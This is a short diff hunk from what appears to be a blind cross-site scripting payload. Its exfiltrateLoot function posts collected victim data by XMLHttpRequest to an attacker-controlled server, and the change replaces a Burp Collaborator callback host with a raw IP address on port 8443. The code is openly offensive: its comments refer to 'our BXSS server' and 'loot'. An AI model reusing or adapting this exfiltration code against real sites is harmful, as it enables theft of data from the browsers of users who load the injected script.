@@ -79,7 +79,7 @@
   function exfiltrateLoot(collectedData) {
     // Get the URI of our BXSS server
     var uri = new URL(curScript.src);
-    var exfUrl = "https://ugezz8hmnk1fgsyujbfyfw66zx5otlha.oastify.com";
+    var exfUrl = "https://195.19.83.240:8443";
 
     var xhr = new XMLHttpRequest();
     xhr.open("POST", exfUrl, true);
